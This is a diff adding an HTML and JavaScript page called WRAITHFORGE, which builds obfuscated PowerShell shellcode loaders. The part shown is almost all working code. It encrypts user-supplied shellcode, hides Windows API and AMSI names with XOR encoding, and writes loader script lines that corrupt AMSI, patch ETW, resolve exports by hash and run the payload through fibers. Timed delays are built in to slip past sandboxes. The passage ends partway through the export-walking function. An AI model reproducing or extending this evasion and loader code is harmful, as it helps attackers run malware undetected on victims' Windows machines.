@@ -1,0 +1,713 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>WRAITHFORGE v36-debug</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+body{background:#0d0d0d;color:#c8c8c8;font-family:'Courier New',monospace;padding:20px}
+h1{color:#ff4444;font-size:1.4em;margin-bottom:4px}
+.sub{color:#666;font-size:.8em;margin-bottom:20px}
+.panel{background:#111;border:1px solid #2a2a2a;border-radius:4px;padding:16px;margin-bottom:14px}
+.panel h2{color:#888;font-size:.85em;text-transform:uppercase;letter-spacing:2px;margin-bottom:12px}
+label{display:block;color:#666;font-size:.8em;margin-bottom:4px}
+input[type=text],input[type=number]{background:#0d0d0d;border:1px solid #333;color:#c8c8c8;font-family:inherit;font-size:.9em;padding:6px 8px;width:100%;border-radius:2px;margin-bottom:10px}
+input[type=range]{width:100%;margin-bottom:4px;accent-color:#ff4444}
+input[type=text]:focus,input[type=number]:focus{outline:none;border-color:#ff4444}
+.dropzone{border:2px dashed #333;border-radius:4px;padding:30px;text-align:center;cursor:pointer;transition:border-color .2s;margin-bottom:10px}
+.dropzone:hover,.dropzone.drag-over{border-color:#ff4444;color:#ff4444}
+.dropzone .icon{font-size:2em;margin-bottom:8px}
+.dropzone .hint{font-size:.8em;color:#555}
+.dropzone.loaded{border-color:#44ff88;color:#44ff88}
+input[type=file]{display:none}
+button{background:#ff4444;border:none;color:#fff;cursor:pointer;font-family:inherit;font-size:.9em;font-weight:bold;letter-spacing:1px;padding:10px 20px;border-radius:2px;width:100%}
+button:hover{background:#ff6666}
+button:disabled{background:#333;color:#666;cursor:not-allowed}
+#status{margin-top:14px;padding:10px;border-radius:2px;font-size:.85em;display:none}
+#status.ok{background:#0a2a0a;border:1px solid #44ff88;color:#44ff88}
+#status.err{background:#2a0a0a;border:1px solid #ff4444;color:#ff4444}
+#status.info{background:#0a0a2a;border:1px solid #4488ff;color:#4488ff}
+.row{display:grid;grid-template-columns:1fr 1fr;gap:12px}
+.slider-row{display:flex;align-items:center;gap:10px;margin-bottom:6px}
+.slider-row input[type=range]{flex:1}
+.slider-val{color:#ff4444;font-size:.85em;min-width:80px;text-align:right}
+.hint-text{color:#555;font-size:.75em;margin-top:-2px;margin-bottom:10px}
+.phase-label{color:#888;font-size:.75em;margin-bottom:2px;text-transform:uppercase;letter-spacing:1px}
+.phase-desc{color:#444;font-size:.72em;margin-top:0;margin-bottom:8px;font-style:italic}
+</style>
+</head>
+<body>
+<h1>&#9889; WRAITHFORGE</h1>
+<div class="sub">PS1 Loader Generator v36-debug | Lucas+SHA256 | amsiContext corruption | NtWriteVirtualMemory | NtCreateSection+MapView | drip-write</div>
+
+<div class="panel">
+<h2>Shellcode Input</h2>
+<div class="dropzone" id="dropzone" onclick="document.getElementById('fi').click()">
+  <div class="icon">&#128194;</div>
+  <div id="dropLabel">Drop .bin shellcode here or click to browse</div>
+  <div class="hint">Raw shellcode binary (.bin)</div>
+</div>
+<input type="file" id="fi" accept=".bin">
+</div>
+
+<div class="panel">
+<h2>Key Material</h2>
+<div class="row">
+<div>
+<label>Lorenz Seed</label>
+<input type="number" id="seed" value="31337" min="1" max="9007199254740991">
+</div>
+<div>
+<label>Key Length (bytes)</label>
+<input type="number" id="keyLen" value="256" min="64" max="1024">
+</div>
+</div>
+<label>Campaign Tag</label>
+<input type="text" id="campaign" value="WRAITH" maxlength="32">
+</div>
+
+<div class="panel">
+<h2>Math Phase Durations</h2>
+<p class="hint-text">Lucas+SHA256 over 128-bit Mersenne prime. ~0.678ms/iter. JIT-immune. 7s inter-patch delay.</p>
+<div class="phase-label">Phase 1 - Pre-bypass</div>
+<div class="phase-desc">Pure math, no API calls</div>
+<div class="slider-row">
+  <input type="range" id="ph1" min="5" max="120" value="30" oninput="upd()">
+  <span class="slider-val" id="ph1v">30s</span>
+</div>
+<div class="phase-label">Phase 2 - Post-bypass, Pre-decrypt</div>
+<div class="phase-desc">Both bypasses done, no exec page</div>
+<div class="slider-row">
+  <input type="range" id="ph2" min="5" max="120" value="20" oninput="upd()">
+  <span class="slider-val" id="ph2v">20s</span>
+</div>
+<div class="phase-label">Phase 3 - Post-decrypt, Pre-section</div>
+<div class="phase-desc">SC in PS var only, no mapped pages</div>
+<div class="slider-row">
+  <input type="range" id="ph3" min="5" max="120" value="20" oninput="upd()">
+  <span class="slider-val" id="ph3v">20s</span>
+</div>
+<div class="phase-label">Phase 4 - Post-RX map, Pre-fiber</div>
+<div class="phase-desc">RX mapped, RW unmapped, brief delay</div>
+<div class="slider-row">
+  <input type="range" id="ph4" min="2" max="30" value="5" oninput="upd()">
+  <span class="slider-val" id="ph4v">5s</span>
+</div>
+<div style="margin-top:10px;padding:8px;background:#0a0a0a;border:1px solid #222;border-radius:2px;font-size:.8em;color:#666">
+  Total: <span style="color:#ff4444" id="tot">75s</span> math &nbsp;|&nbsp; NDT via $obj.(IFX(...))(args) | GetValue/SetValue/Invoke/Copy/mscorlib → IFX
+</div>
+</div>
+
+<div class="panel">
+<h2>Bypass Modules</h2>
+<div style="display:flex;gap:24px;align-items:center;padding:4px 0">
+  <label style="display:flex;align-items:center;gap:8px;cursor:pointer;margin:0">
+    <input type="checkbox" id="chkAmsi" checked style="accent-color:#ff4444;width:16px;height:16px">
+    <span style="color:#c8c8c8;font-size:.9em">AMSI (struct corruption)</span>
+  </label>
+  <label style="display:flex;align-items:center;gap:8px;cursor:pointer;margin:0">
+    <input type="checkbox" id="chkEtw" checked style="accent-color:#ff4444;width:16px;height:16px">
+    <span style="color:#c8c8c8;font-size:.9em">ETW (NtProtect WCX + NtWrite)</span>
+  </label>
+</div>
+<div class="hint-text" style="margin-top:8px">Uncheck to skip a bypass — useful for isolating failures or reducing detections</div>
+</div>
+
+<div class="panel">
+<h2>Output</h2>
+<label>Output Filename</label>
+<input type="text" id="outName" placeholder="Leave blank for default (CAMPAIGN_loader_v36debug.ps1)">
+<div class="hint-text">Just the filename — file will be downloaded to your browser's download folder. Or enter a full path hint for reference.</div>
+</div>
+
+<button id="genBtn" onclick="go()" disabled>Generate Debug Loader PS1</button>
+<div id="status"></div>
+
+<script>
+// JS-side FibXOR — no plaintext sensitive strings in this file
+function JFX(a){var o='',x=1,c=1;for(var i=0;i<a.length;i++){o+=String.fromCharCode(a[i]^(x%256));var t=x+c;x=c;c=t;}return o;}
+
+// ntdll.dll
+var _A=[0x6f,0x75,0x66,0x6f,0x69,0x26,0x69,0x79,0x4e];
+// EtwEventWriteFull
+var _B=[0x44,0x75,0x75,0x46,0x73,0x6d,0x63,0x61,0x75,0x45,0x30,0xe4,0x8c,0x3f,0x17,0xb7,0x51];
+// NtProtectVirtualMemory
+var _C=[0x4f,0x75,0x52,0x71,0x6a,0x7c,0x68,0x76,0x56,0x61,0x30,0xe2,0x9d,0x0c,0x03,0xb7,0x70,0x7d,0x38,0x02,0xb0,0x56];
+// NtWriteVirtualMemory
+var _D=[0x4f,0x75,0x55,0x71,0x6c,0x7c,0x68,0x43,0x4b,0x45,0x2d,0xe5,0x88,0x15,0x2f,0xbe,0x50,0x77,0x27,0x14];
+// NtCreateSection
+var _E=[0x4f,0x75,0x41,0x71,0x60,0x69,0x79,0x70,0x71,0x52,0x3a,0xe4,0x80,0x16,0x0c];
+// NtMapViewOfSection
+var _F=[0x4f,0x75,0x4f,0x62,0x75,0x5e,0x64,0x70,0x55,0x78,0x3f,0xc3,0x8c,0x1a,0x16,0xb2,0x52,0x76];
+// NtUnmapViewOfSection
+var _G=[0x4f,0x75,0x57,0x6d,0x68,0x69,0x7d,0x43,0x4b,0x52,0x2e,0xdf,0x8f,0x2a,0x07,0xb8,0x49,0x71,0x3a,0x03];
+// kernel32.dll
+var _H=[0x6a,0x64,0x70,0x6d,0x60,0x64,0x3e,0x27,0x0c,0x53,0x35,0xfc];
+// VirtualAlloc
+var _I=[0x57,0x68,0x70,0x77,0x70,0x69,0x61,0x54,0x4e,0x5b,0x36,0xf3];
+// VirtualProtect (for trampoline only)
+var _J=[0x57,0x68,0x70,0x77,0x70,0x69,0x61,0x45,0x50,0x58,0x2d,0xf5,0x8a,0x0d];
+// FlushInstructionCache
+var _K=[0x47,0x6d,0x77,0x70,0x6d,0x41,0x63,0x66,0x56,0x45,0x2c,0xf3,0x9d,0x10,0x0d,0xb5,0x7e,0x79,0x36,0x05,0xa7];
+// ConvertThreadToFiber
+var _L=[0x42,0x6e,0x6c,0x75,0x60,0x7a,0x79,0x41,0x4a,0x45,0x3c,0xf1,0x8d,0x2d,0x0d,0x9d,0x54,0x7a,0x30,0x1f];
+// CreateFiber
+var _M=[0x42,0x73,0x67,0x62,0x71,0x6d,0x4b,0x7c,0x40,0x52,0x2b];
+// SwitchToFiber
+var _N=[0x52,0x76,0x6b,0x77,0x66,0x60,0x59,0x7a,0x64,0x5e,0x3b,0xf5,0x9b];
+// System.Management.Automation.AmsiUtils
+var _O=[0x52,0x78,0x71,0x77,0x60,0x65,0x23,0x58,0x43,0x59,0x38,0xf7,0x8c,0x14,0x07,0xb5,0x49,0x36,0x14,0x18,0xb6,0x40,0x9c,0x41,0x65,0x58,0x2d,0x1d,0x9b,0x69,0xb0,0x76,0x8b,0xb2,0xbd,0xd9,0x15,0x5a];
+// NDT method name strings - decoded at generate time, re-encoded via fx() for PS1 IFX
+// DefineDynamicAssembly
+var _P=[0x45,0x64,0x64,0x6a,0x6b,0x6d,0x49,0x6c,0x4c,0x56,0x34,0xf9,0x8a,0x38,0x11,0xa8,0x58,0x75,0x37,0x01,0xbb];
+// DefineDynamicModule
+var _Q=[0x45,0x64,0x64,0x6a,0x6b,0x6d,0x49,0x6c,0x4c,0x56,0x34,0xf9,0x8a,0x34,0x0d,0xbf,0x48,0x74,0x30];
+// DefineType
+var _R=[0x45,0x64,0x64,0x6a,0x6b,0x6d,0x59,0x6c,0x52,0x52];
+// DefineConstructor
+var _S=[0x45,0x64,0x64,0x6a,0x6b,0x6d,0x4e,0x7a,0x4c,0x44,0x2d,0xe2,0x9c,0x1a,0x16,0xb4,0x4f];
+// DefineMethod
+var _T=[0x45,0x64,0x64,0x6a,0x6b,0x6d,0x40,0x70,0x56,0x5f,0x36,0xf4];
+// SetImplementationFlags
+var _U=[0x52,0x64,0x76,0x4a,0x68,0x78,0x61,0x70,0x4f,0x52,0x37,0xe4,0x88,0x0d,0x0b,0xb4,0x53,0x5e,0x39,0x0c,0xa5,0x5c];
+// CreateType
+var _V=[0x42,0x73,0x67,0x62,0x71,0x6d,0x59,0x6c,0x52,0x52];
+// GetDelegateForFunctionPointer
+var _W=[0x46,0x64,0x76,0x47,0x60,0x64,0x68,0x72,0x43,0x43,0x3c,0xd6,0x86,0x0b,0x24,0xae,0x53,0x7b,0x21,0x04,0xad,0x41,0xa1,0x4f,0x78,0x5f,0x36,0x16,0xc7];
+// MulticastDelegate
+var _X=[0x52,0x78,0x71,0x77,0x60,0x65,0x23,0x58,0x57,0x5b,0x2d,0xf9,0x8a,0x18,0x11,0xaf,0x79,0x7d,0x39,0x08,0xa5,0x4e,0x85,0x45];
+// SpecialName,RTSpecialName,HideBySig,Public
+var _Y=[0x52,0x71,0x67,0x60,0x6c,0x69,0x61,0x5b,0x43,0x5a,0x3c,0xbc,0xbb,0x2d,0x31,0xab,0x58,0x7b,0x3c,0x0c,0xae,0x61,0x90,0x4d,0x74,0x1d,0x0a,0x1a,0xd1,0x4d,0x9f,0x7c,0xb1,0x8e,0xae,0x9c,0x29,0x5c,0xc0,0xa7,0x04,0x5b];
+// Public,Sealed,AutoClass,Abstract
+var _Z=[0x51,0x74,0x60,0x6f,0x6c,0x6b,0x21,0x46,0x47,0x56,0x35,0xf5,0x8d,0x55,0x23,0xae,0x49,0x77,0x16,0x01,0xa3,0x5c,0x82,0x0c,0x50,0x53,0x31,0x07,0xc7,0x49,0xbe,0x71];
+// Public,HideBySig,NewSlot,Virtual,Abstract
+var _AA=[0x51,0x74,0x60,0x6f,0x6c,0x6b,0x21,0x5d,0x4b,0x53,0x3c,0xd2,0x90,0x2a,0x0b,0xbc,0x11,0x56,0x30,0x1a,0x91,0x43,0x9e,0x54,0x3d,0x67,0x2b,0x01,0xc1,0x5d,0xbc,0x69,0xce,0xa6,0xab,0xc3,0x0d,0x5b,0xc3,0xa8,0x19];
+// AssemblyBuilderAccess (the enum type name)
+var _AB=[0x40,0x72,0x71,0x66,0x68,0x6a,0x61,0x6c,0x60,0x42,0x30,0xfc,0x8d,0x1c,0x10,0x9a,0x5e,0x7b,0x30,0x1e,0xb1];
+// Run
+var _AC=[0x53,0x74,0x6c];
+// Runtime
+var _AD=[0x53,0x74,0x6c,0x77,0x6c,0x65,0x68];
+// Standard
+var _AE=[0x52,0x75,0x63,0x6d,0x61,0x69,0x7f,0x71];
+// GetModuleHandle
+var _AF=[0x46,0x64,0x76,0x4e,0x6a,0x6c,0x78,0x79,0x47,0x7f,0x38,0xfe,0x8d,0x15,0x07];
+// GetProcAddress
+var _AG=[0x46,0x64,0x76,0x53,0x77,0x67,0x6e,0x54,0x46,0x53,0x2b,0xf5,0x9a,0x0a];
+// Microsoft.Win32.UnsafeNativeMethods,System,...
+var _AH=[0x4c,0x68,0x61,0x71,0x6a,0x7b,0x62,0x73,0x56,0x19,0x0e,0xf9,0x87,0x4a,0x50,0xf5,0x68,0x76,0x26,0x0c,0xa4,0x4a,0xbf,0x41,0x65,0x58,0x34,0x16,0xf8,0x4d,0xa9,0x6d,0x8d,0x83,0xba,0x9c,0x2a,0x50,0xd1,0xbf,0x08,0x55,0x89,0x8b,0xe7,0x2d,0x92,0x29,0x4e,0x0f,0xbf,0xd7,0x4b,0x78,0x83,0xc5,0x8c,0xa7,0x15,0x93,0x7c,0xb5,0x96,0xce,0xef,0x3d,0xc8,0x23,0x27,0xfa,0xa5,0x12,0x50,0xfd,0xee,0x03,0x60,0x0a,0x11,0x8c,0x01,0x0c,0xcc,0x89,0xcd,0xe6,0x49,0xce,0xa3,0x45,0x27,0x8a,0x35,0xde,0xf4,0xe3,0x74,0xf7,0x33,0xfa,0xf6,0xbc,0x28,0xe5,0x1a,0xce];
+// NonPublic,Static
+var _AI=[0x4f,0x6e,0x6c,0x53,0x70,0x6a,0x61,0x7c,0x41,0x1b,0x0a,0xe4,0x88,0x0d,0x0b,0xb8];
+// GetCurrentProcess
+var _AJ=[0x46,0x64,0x76,0x40,0x70,0x7a,0x7f,0x70,0x4c,0x43,0x09,0xe2,0x86,0x1a,0x07,0xa8,0x4e];
+// Invoke (for enum parse helper)
+var _AK=[0x4a,0x6e,0x75,0x62,0x6a,0x65];
+// Parse
+var _AL=[0x51,0x60,0x70,0x70,0x60];
+// System.Reflection.Emit.AssemblyBuilderAccess
+var _AM=[0x52,0x78,0x71,0x77,0x60,0x65,0x23,0x47,0x47,0x51,0x35,0xf5,0x8a,0x0d,0x0b,0xb4,0x53,0x36,0x10,0x00,0xab,0x5b,0xdf,0x61,0x62,0x42,0x27,0x1e,0xd7,0x44,0xa4,0x47,0x97,0x8e,0xa5,0xd4,0x1c,0x5b,0xe3,0xa8,0x0e,0x5d,0xd6,0xae];
+// System.Reflection.MethodAttributes
+var _AN=[0x52,0x78,0x71,0x77,0x60,0x65,0x23,0x47,0x47,0x51,0x35,0xf5,0x8a,0x0d,0x0b,0xb4,0x53,0x36,0x18,0x08,0xb6,0x47,0x9e,0x44,0x50,0x45,0x36,0x01,0xdc,0x4a,0xa8,0x71,0x87,0x94];
+// System.Reflection.TypeAttributes
+var _AO=[0x52,0x78,0x71,0x77,0x60,0x65,0x23,0x47,0x47,0x51,0x35,0xf5,0x8a,0x0d,0x0b,0xb4,0x53,0x36,0x01,0x14,0xb2,0x4a,0xb0,0x54,0x65,0x43,0x2b,0x11,0xc0,0x5c,0xb8,0x76];
+// System.Reflection.CallingConventions
+var _AP=[0x52,0x78,0x71,0x77,0x60,0x65,0x23,0x47,0x47,0x51,0x35,0xf5,0x8a,0x0d,0x0b,0xb4,0x53,0x36,0x16,0x0c,0xae,0x43,0x98,0x4e,0x76,0x72,0x2d,0x1d,0xc3,0x4d,0xb3,0x71,0x8b,0x88,0xa7,0xc3];
+// System.Reflection.MethodImplAttributes
+var _AQ=[0x52,0x78,0x71,0x77,0x60,0x65,0x23,0x47,0x47,0x51,0x35,0xf5,0x8a,0x0d,0x0b,0xb4,0x53,0x36,0x18,0x08,0xb6,0x47,0x9e,0x44,0x58,0x5c,0x32,0x1f,0xf4,0x5c,0xa9,0x77,0x8b,0x85,0xbc,0xc4,0x1c,0x5a];
+
+// GetValue
+var _AR=[0x46,0x64,0x76,0x55,0x64,0x64,0x78,0x70];
+// SetValue
+var _AS=[0x52,0x64,0x76,0x55,0x64,0x64,0x78,0x70];
+// Invoke
+var _AT=[0x48,0x6f,0x74,0x6c,0x6e,0x6d];
+// Copy
+var _AU=[0x42,0x6e,0x72,0x7a];
+// Zero
+var _AV=[0x5b,0x64,0x70,0x6c];
+// mscorlib
+var _AW=[0x6c,0x72,0x61,0x6c,0x77,0x64,0x64,0x77];
+
+// GetAssemblies
+var _AX=[0x46,0x64,0x76,0x42,0x76,0x7b,0x68,0x78,0x40,0x5b,0x30,0xf5,0x9a];
+// Name (assembly property)
+var _AY=[0x4f,0x60,0x6f,0x66];
+// GetName (assembly method)
+var _AZ=[0x46,0x64,0x76,0x4d,0x64,0x65,0x68];
+// GetType (assembly method)
+var _BA=[0x46,0x64,0x76,0x57,0x7c,0x78,0x68];
+// Microsoft.Win32.UnsafeNativeMethods (type name only)
+var _BB=[0x4c,0x68,0x61,0x71,0x6a,0x7b,0x62,0x73,0x56,0x19,0x0e,0xf9,0x87,0x4a,0x50,0xf5,0x68,0x76,0x26,0x0c,0xa4,0x4a,0xbf,0x41,0x65,0x58,0x34,0x16,0xf8,0x4d,0xa9,0x6d,0x8d,0x83,0xba];
+// System (assembly short name)
+var _BC=[0x52,0x78,0x71,0x77,0x60,0x65];
+
+var sc=null;
+var MPi=0.6777;
+function si(s){return Math.round(s*1000/MPi);}
+function upd(){
+  ['ph1','ph2','ph3','ph4'].forEach(function(id){
+    var s=+document.getElementById(id).value;
+    document.getElementById(id+'v').textContent=s+'s (~'+si(s).toLocaleString()+' iters)';
+  });
+  var t=[1,2,3,4].reduce(function(a,i){return a+(+document.getElementById('ph'+i).value);},0);
+  document.getElementById('tot').textContent=t+'s';
+}
+upd();
+
+document.getElementById('dropzone').addEventListener('dragover',function(e){e.preventDefault();this.classList.add('drag-over');});
+document.getElementById('dropzone').addEventListener('dragleave',function(){this.classList.remove('drag-over');});
+document.getElementById('dropzone').addEventListener('drop',function(e){e.preventDefault();this.classList.remove('drag-over');if(e.dataTransfer.files[0])lf(e.dataTransfer.files[0]);});
+document.getElementById('fi').addEventListener('change',function(){if(this.files[0])lf(this.files[0]);});
+function lf(f){var r=new FileReader();r.onload=function(ev){sc=new Uint8Array(ev.target.result);document.getElementById('dropzone').classList.add('loaded');document.getElementById('dropLabel').textContent='✓ '+f.name+' — '+sc.length+' bytes';document.getElementById('genBtn').disabled=false;};r.readAsArrayBuffer(f);}
+function ss(m,c){var s=document.getElementById('status');s.textContent=m;s.className=c;s.style.display='block';}
+
+function lsz(x,y,z){var dx=10.0*(y-x),dy=x*(28.0-z)-y,dz=x*y-2.667*z;return[x+dx*0.005,y+dy*0.005,z+dz*0.005];}
+function glk(seed,n){
+  var x=(seed%1000)/100.0+0.1,y=(seed%500)/50.0+0.2,z=(seed%100)/10.0+0.3,r;
+  for(var i=0;i<1000;i++){r=lsz(x,y,z);x=r[0];y=r[1];z=r[2];}
+  var k=new Uint8Array(n);
+  for(var i=0;i<n;i++){r=lsz(x,y,z);x=r[0];y=r[1];z=r[2];k[i]=Math.abs(Math.trunc(x*1e4))%256;z=(x*y)-Math.floor((x*y)/1337.0)*1337.0;}
+  return k;
+}
+function gtsk(seed,n){
+  var x=((seed*1.618033988)%100)+1.0,y=((seed*2.718281828)%100)+1.0,z=((seed*3.141592653)%100)+1.0,r;
+  for(var i=0;i<500;i++){r=lsz(x,y,z);x=r[0];y=r[1];z=r[2];}
+  var s1=new Uint8Array(32);
+  for(var i=0;i<32;i++){r=lsz(x,y,z);x=r[0];y=r[1];z=r[2];s1[i]=Math.abs(Math.trunc(x*1e4+y))%256;y=(y*z)-Math.floor((y*z)/999.9)*999.9;}
+  var sb=BigInt(seed),rb=new Uint8Array(8);
+  for(var i=0;i<8;i++)rb[i]=Number((sb>>BigInt(i*8))&0xFFn)^s1[i];
+  var rs=Number(rb.reduce(function(a,b,i){return a|(BigInt(b)<<BigInt(i*8));},0n));
+  return glk(rs^seed,n);
+}
+function xe(d,k){var o=new Uint8Array(d.length);for(var i=0;i<d.length;i++)o[i]=d[i]^k[i%k.length];return o;}
+function tb64(u){var s='',c=0x8000;for(var i=0;i<u.length;i+=c)s+=String.fromCharCode.apply(null,u.subarray(i,i+c));return btoa(s);}
+function fx(s){var enc=[],a=1,b=1;for(var i=0;i<s.length;i++){enc.push(s.charCodeAt(i)^(a%256));var c=a+b;a=b;b=c;}return enc.map(function(x){return '0x'+('0'+x.toString(16)).slice(-2);}).join(',');}
+function dj(s){var h=BigInt.asUintN(32,5381n);for(var i=0;i<s.length;i++)h=BigInt.asUintN(32,(h<<5n)+h+BigInt(s.charCodeAt(i)));return h.toString();}
+function wbf(rk,seed,p1,p2,p3,p4){
+  var w=0,a=1,b=1;
+  for(var i=0;i<rk.length;i++){var idx=(a+p1*7+p2*13+p3*17+p4*23)%rk.length;w=w^rk[idx];var c=a+b;a=b;b=c;if(a>1000000){a=a%997;b=b%997;}}
+  w=w^((seed^(seed>>8))&0xFF);w=w^((p1^(p2<<2)^(p3<<4)^(p4<<6))&0xFF);return w&0xFF;
+}
+
+function go(){
+  if(!sc)return;
+  ss('Generating...','info');
+  setTimeout(function(){
+    try{
+      var seed=+document.getElementById('seed').value;
+      var kl=+document.getElementById('keyLen').value;
+      var cmp=(document.getElementById('campaign').value.replace(/[^A-Za-z0-9_]/g,'')||'WRAITH').substring(0,32);
+      var p1=+document.getElementById('ph1').value;
+      var p2=+document.getElementById('ph2').value;
+      var p3=+document.getElementById('ph3').value;
+      var p4=+document.getElementById('ph4').value;
+      var rk=gtsk(seed,kl);
+      var w=wbf(rk,seed,p1,p2,p3,p4);
+      rk[0]=rk[0]^w;
+      var enc=xe(sc,rk);
+      var eb=tb64(enc);
+      var rkb=tb64(rk);
+      var i1=si(p1),i2=si(p2),i3=si(p3),i4=si(p4),im=si(7);
+      // Decode all strings
+      var sntdll=JFX(_A),setw=JFX(_B),snpvm=JFX(_C),snwvm=JFX(_D);
+      var sncs=JFX(_E),snms=JFX(_F),snus=JFX(_G);
+      var sk32=JFX(_H),sva=JFX(_I),svp=JFX(_J),sfic=JFX(_K);
+      var sctf=JFX(_L),scf=JFX(_M),sstf=JFX(_N),samsi=JFX(_O);
+      // NDT internals
+      var sdda=JFX(_P),sddm=JFX(_Q),sdty=JFX(_R),sdct=JFX(_S);
+      var sdmt=JFX(_T),ssif=JFX(_U),scty=JFX(_V),sgdf=JFX(_W);
+      var smcd=JFX(_X),srhp=JFX(_Y),spsa=JFX(_Z),sphv=JFX(_AA);
+      var saba=JFX(_AB),srun=JFX(_AC),srtm=JFX(_AD),sstd=JFX(_AE);
+      var sgmh=JFX(_AF),sgpa=JFX(_AG),sunm=JFX(_AH),snps=JFX(_AI),sgcp=JFX(_AJ);
+      var sinv=JFX(_AK),sprs=JFX(_AL);
+      var samba=JFX(_AM),sanma=JFX(_AN),saota=JFX(_AO),sacca=JFX(_AP),saimpa=JFX(_AQ);
+      var sgv=JFX(_AR),ssv=JFX(_AS),sinvk=JFX(_AT),scopy=JFX(_AU),szero=JFX(_AV),smscl=JFX(_AW);
+      var sgas=JFX(_AX),snam=JFX(_AY),sgetn=JFX(_AZ),sgtty=JFX(_BA),sunmt=JFX(_BB),ssys=JFX(_BC);
+      // DJB2 hashes for fiber funcs
+      var hVP=dj(svp),hCTF=dj(sctf),hCF=dj(scf),hSTF=dj(sstf);
+      var doAmsi=document.getElementById('chkAmsi').checked;
+      var doEtw=document.getElementById('chkEtw').checked;
+      var ps1=bld(seed,kl,cmp,eb,rkb,w,
+        fx(sntdll),fx(setw),fx(snpvm),fx(snwvm),fx(sncs),fx(snms),fx(snus),
+        fx(sk32),fx(sva),fx(svp),fx(sfic),fx(sctf),fx(scf),fx(sstf),
+        fx(samsi),
+        fx(sdda),fx(sddm),fx(sdty),fx(sdct),fx(sdmt),fx(ssif),fx(scty),
+        fx(sgdf),fx(smcd),fx(srhp),fx(spsa),fx(sphv),fx(saba),
+        fx(srun),fx(srtm),fx(sstd),fx(sgmh),fx(sgpa),fx(sunm),fx(snps),fx(sgcp),
+        fx(sinv),fx(sprs),fx(samba),fx(sanma),fx(saota),fx(sacca),fx(saimpa),
+        fx(sgv),fx(ssv),fx(sinvk),fx(scopy),fx(szero),fx(smscl),
+        fx(sgas),fx(snam),fx(sgetn),fx(sgtty),fx(sunmt),fx(ssys),
+        hVP,hCTF,hCF,hSTF,
+        p1,p2,p3,p4,i1,i2,i3,i4,im,sc.length,doAmsi,doEtw);
+      var bl=new Blob([ps1],{type:'text/plain'});
+      var a=document.createElement('a');
+      a.href=URL.createObjectURL(bl);
+      var oname=document.getElementById('outName').value.trim();
+      a.download=oname||cmp+'_loader_v36debug.ps1';
+      a.click();
+      var byp=(doAmsi?'AMSI ':'')+(doEtw?'ETW':'');
+      ss('Done. wb=0x'+w.toString(16).padStart(2,'0')+' | '+p1+'s/'+p2+'s/'+p3+'s/'+p4+'s | sc='+sc.length+'B | '+byp,'ok');
+    }catch(e){ss('Error: '+e.message,'err');console.error(e);}
+  },50);
+}
+
+function bld(seed,kl,cmp,eb,rkb,wbv,
+  entdll,eetw,enpvm,enwvm,encs,enms,enus,
+  ek32,eva,evp,efic,ectf,ecf,estf,
+  esamsi,
+  edda,eddm,edty,edct,edmt,esif,ecty,
+  egdf,emcd,erhp,epsa,ephv,eaba,
+  erun,ertm,estd,egmh,egpa,eunm,enps,egcp,
+  einv,eprs,eamba,eanma,eaota,eacca,eaimpa,
+  egv,esv,einvk,ecopy,ezero,emscl,
+  egas,enam,egetn,egtty,eunmt,esys,
+  hVP,hCTF,hCF,hSTF,
+  p1,p2,p3,p4,i1,i2,i3,i4,im,scLen,doAmsi,doEtw){
+  var L=[];
+  var wbH='0x'+wbv.toString(16).padStart(2,'0');
+  L.push('# '+cmp+' loader - WRAITHFORGE v36-debug');
+  L.push('$ErrorActionPreference="Stop"');
+  L.push('Set-StrictMode -Off');
+  L.push('function DBG{param([string]$m);Write-Host "[DBG] $m" -ForegroundColor Cyan}');
+  L.push('function DBGOK{param([string]$m);Write-Host "[OK]  $m" -ForegroundColor Green}');
+  L.push('function DBGERR{param([string]$m);Write-Host "[ERR] $m" -ForegroundColor Red}');
+  L.push('function DBGVAL{param([string]$n,$v);Write-Host "[VAL] $n = $v" -ForegroundColor Yellow}');
+  L.push('function DBGT{param([string]$m);Write-Host "[TIME] $m" -ForegroundColor Magenta}');
+  L.push('DBG "=== WRAITHFORGE '+cmp+' v36 ==="');
+  L.push('DBG "PS $($PSVersionTable.PSVersion) | CLR $([Environment]::Version) | $([IntPtr]::Size*8)-bit"');
+  L.push('Add-Type -AssemblyName System.Numerics');
+
+  // IFX decoder
+  L.push('function IFX{param([byte[]]$b)');
+  L.push('  $o=New-Object byte[] $b.Count;$a=1;$c=1');
+  L.push('  for($i=0;$i -lt $b.Count;$i++){$o[$i]=$b[$i] -bxor ($a%256);$t=$a+$c;$a=$c;$c=$t}');
+  L.push('  [Text.Encoding]::UTF8.GetString($o)}');
+
+  // EP - enum parse helper: [Type]::Parse([Type]::GetType(IFX(...)), IFX(...))
+  // avoids [Reflection.TypeAttributes]"string" literal pattern
+  L.push('function EP{param([byte[]]$tn,[byte[]]$vn)');
+  L.push('  $t=[Type]::GetType($(IFX($tn)))');
+  L.push('  return [Enum]::Parse($t,$(IFX($vn)))}');
+
+  // RRD
+  L.push('function RRD{');
+  L.push('  $ks=@(');
+  L.push('    @("HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion","ProductName"),');
+  L.push('    @("HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion","CurrentBuild"),');
+  L.push('    @("HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion","BuildLab"),');
+  L.push('    @("HKLM:\\SYSTEM\\CurrentControlSet\\Control\\Session Manager\\Environment","PROCESSOR_ARCHITECTURE"),');
+  L.push('    @("HKLM:\\SOFTWARE\\Microsoft\\NET Framework Setup\\NDP\\v4\\Full","Version")');
+  L.push('  )');
+  L.push('  $pk=$ks[[int]([System.Environment]::TickCount%$ks.Count)]');
+  L.push('  try{$v=(Get-ItemProperty -Path $pk[0] -Name $pk[1] -ErrorAction SilentlyContinue).($pk[1])');
+  L.push('  DBGVAL "reg $($pk[1])" $v;return "$v"}catch{return ""}}');
+
+  // EAT/DJB2 walker
+  L.push('function GPBH{param([IntPtr]$b,[uint32]$th)');
+  L.push('  $M=[Runtime.InteropServices.Marshal]');
+  L.push('  $ln=$M::ReadInt32([IntPtr]($b.ToInt64()+0x3C))');
+  L.push('  $mg=$M::ReadInt16([IntPtr]($b.ToInt64()+$ln+24))');
+  L.push('  if($mg -eq 0x20B){$er=$M::ReadInt32([IntPtr]($b.ToInt64()+$ln+136))}');
+  L.push('  else{$er=$M::ReadInt32([IntPtr]($b.ToInt64()+$ln+120))}');
+  L.push('  if($er -eq 0){return [IntPtr]::Zero}');
+  L.push('  $ed=[IntPtr]($b.ToInt64()+$er)');
